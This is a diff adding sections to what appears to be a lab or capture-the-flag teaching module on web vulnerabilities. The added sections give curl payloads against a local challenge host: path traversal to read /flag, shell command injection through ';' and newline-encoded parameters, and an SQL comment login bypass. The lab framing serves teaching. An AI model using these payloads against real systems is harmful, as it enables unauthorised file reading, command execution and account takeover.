@@ -22,6 +22,49 @@ This module walks through the fundamentals of client-side web vulnerabilities:
 
 ---
 
+## Path Traversal
+
+Accessing files outside the web server's intended root directory using `../` sequences. Using `--path-as-is` prevents `curl` from collapsing dot-segments locally before sending the HTTP request:
+
+```bash
+# Direct traversal out of /repository
+curl -v --path-as-is "http://challenge.localhost/repository/../../flag"
+
+# Traversing out of nested static path /serve/fortunes
+curl -v --path-as-is "http://challenge.localhost/serve/fortunes/../../../flag"
+```
+
+---
+
+## Command Injection
+
+Injecting shell metacharacters (`;` or URL-encoded newline `%0A`) into parameters passed unsanitized to a system shell:
+
+```bash
+# Semicolon command separator
+curl -v "http://challenge.localhost/task?file-or-directory=hello+%3B+ls"
+
+# Newline injection (%0A) after expected wildcard argument
+curl "http://challenge.localhost/task?filepath=*+%0A+cat+/flag"
+```
+
+---
+
+## Authentication Bypass & SQL Injection
+
+Injecting SQL comment sequences (`"--` or `'--`) into login form parameters so the trailing password check is commented out:
+
+```bash
+curl -i "http://challenge.localhost/" \
+  -X POST \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  --data-raw 'username=admin"--&password=password'
+```
+
+*(Also tested with single-quote termination `username=admin'--&password=password` depending on backend query quoting.)*
+
+---
+
 ## Cross-Site Scripting (XSS)
 
 XSS allows an attacker to inject and execute JavaScript in the context of a target website inside another user's browser.
